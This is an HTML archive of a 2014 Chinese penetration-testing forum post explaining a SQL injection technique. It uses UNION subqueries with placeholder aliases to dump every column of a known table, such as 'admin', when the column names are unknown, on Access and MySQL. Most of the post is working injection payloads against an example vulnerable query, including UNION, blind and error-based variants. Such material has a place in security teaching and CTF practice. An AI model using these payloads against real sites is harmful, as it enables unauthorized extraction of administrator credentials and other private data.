@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>一个注入小技巧：利用子查询忽略字段名</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>一个注入小技巧：利用子查询忽略字段名</h1>
+
+<div class="meta">
+
+作者：zcgonvh
+
+<br>
+
+发布时间：2014-11-18 00:34:01
+
+<br>
+
+浏览：7268
+
+&nbsp;&nbsp;
+
+评论：32
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">一个注入小技巧：利用子查询忽略字段名</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-11-18 00:34:01</span>
+<span class="meta_comments"><a href="articles-28531.html#comments">32</a></span>
+                        <span class="meta_author"><a href="members-profile-6893.html" title="zcgonvh" rel="author" class="article-meta-data"><i class="fa fa-user"></i>zcgonvh</a></span>
+                        <span class="meta_eyes">7268</span>
+                        <span class="meta_thumbs_up">4</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+之前在乌云发过，不知非首发还算不算原创<br>
+嗯。。其实我只是需要个发帖数来看帖子，一时间想不到发什么只能发个旧的了<br>
+---------<br>
+条件：已知表名，字段名未知，数据库本身支持子查询<br>
+对付access和mysql4.0.5以上比较有用，也可以用来偷懒，比如从各种ctf的flag表里面读数据<br>
+思路：在子查询里面写针对目标表的联合查询：第一个查询以常量为每一个字段占位，同时指定别名；紧随其后的联合查询查询目标表所有字段(*)；最后对这个子查询的结果集进行联合查询或盲注。<br>
+例如有注入点：<div id="code0"><pre><code class="sql">select title,time,author,content from article where id={inject here}</code></pre></div>字段为四，已知表名admin，admin字段未知<br>
+先猜测admin表字段总数，在子查询中加入order by，999999999 为不存在的id：<div id="code1"><pre><code class="sql">select title,time,author,content from article where id=999999999 <br>
+union select 1,2,3,4 from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;select * from admin order by 1<br>
+)</code></pre></div>假设获得字段总数为五，构造子查询的联合查询语句并指定别名：<div id="code2"><pre><code class="sql">select 1 as field_1,2 as field_2,3 as field_3,4 as field_4,5 as field_5 <br>
+from admin where 1=2 <br>
+union select * from admin</code></pre></div>最后对这个子查询结果集进行查询即可：<div id="code3"><pre><code class="sql">select title,time,author,content from article where id=999999999 <br>
+union select 1,2,3,<br>
+&nbsp; &nbsp;field_1&amp;'|'&amp;field_2&amp;'|'&amp;field_3&amp;'|'&amp;field_4&amp;'|'&amp;field_5<br>
+&nbsp; &nbsp;from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp; select 1 as field_1,2 as field_2,3 as field_3,4 as field_4,5 as field_5 <br>
+&nbsp; &nbsp;&nbsp; &nbsp; from admin where 1=2 <br>
+&nbsp; &nbsp;&nbsp; &nbsp; union select * from admin<br>
+&nbsp; &nbsp;)</code></pre></div>当数据库为access时，可以不指定别名，access为未命名的表达式自动添加别名，第一个为Expr1000，第二个为Expr1001。于是以上语句可变为：<div id="code4"><pre><code class="sql">select title,time,author,content from article where id=999999999 <br>
+union select 1 as x,2 as xx,3 as xxx,<br>
+&nbsp; &nbsp;Expr1000&amp;'|'&amp;Expr1001&amp;'|'&amp;Expr1002&amp;'|'&amp;Expr1003&amp;'|'&amp;Expr1004 as xxxx <br>
+&nbsp; &nbsp;from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp; select 1,2,3,4,5 from admin where 1=2 <br>
+&nbsp; &nbsp;&nbsp; &nbsp; union select * from admin<br>
+&nbsp; &nbsp;)</code></pre></div>注意如果原始语句中存在表达式，则这种查询方式可能不正确。<br>
+<br>
+需要加条件的时候，再套一层子查询：<div id="code5"><pre><code class="sql">select title,time,author,content from article where id=999999999 <br>
+union select 1,2,3,<br>
+&nbsp; &nbsp;field_1&amp;'|'&amp;field_2&amp;'|'&amp;field_3&amp;'|'&amp;field_4&amp;'|'&amp;field_5 from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;select * from (<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;select 1 as field_1,2 as field_2,3 as field_3,4 as field_4,5 as field_5 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;from admin where 1=2 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;union select * from admin<br>
+&nbsp; &nbsp;&nbsp; &nbsp;) where field_1 not in (1)<br>
+&nbsp; &nbsp;)</code></pre></div>盲注的时候可以这样(用于回显不同时)：<div id="code6"><pre><code class="sql">select title,time,author,content from article where id=999999999 or(<br>
+&nbsp; &nbsp; select top 1 len(field_1) from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;select 1 as field_1,2,3,4,5 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;from admin where 1=2 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;union select * from admin<br>
+&nbsp; &nbsp; )<br>
+)&gt;0</code></pre></div>也可以这样(用于因多次代入无论如何都报错时，或500/200的区别时)：<div id="code7"><pre><code class="sql">select title,time,author,content from article where id=999999999 or <br>
+iif(<br>
+&nbsp; &nbsp; (select top 1 len(field_1) from(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; select 1 as field_1,2,3,4,5 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; from admin where 1=2 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; union select * from admin<br>
+&nbsp; &nbsp;&nbsp; &nbsp;)<br>
+&nbsp; &nbsp; )&gt;0,<br>
+&nbsp; &nbsp; 1,<br>
+&nbsp; &nbsp; (select 2 from multi_rows_table)<br>
+)=1</code></pre></div>需要multi_rows_table记录数大于1，mysql中可将iif换为if<br>
+最后，部分数据库需要对子查询指定别名(access不用指定所以没写)。<br>
+<br>
+“妈妈再也不担心我的access注入了！”</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/68/93_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6893.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">zcgonvh</span></a><span class="posts">27篇文章</span><span class="posts">519篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
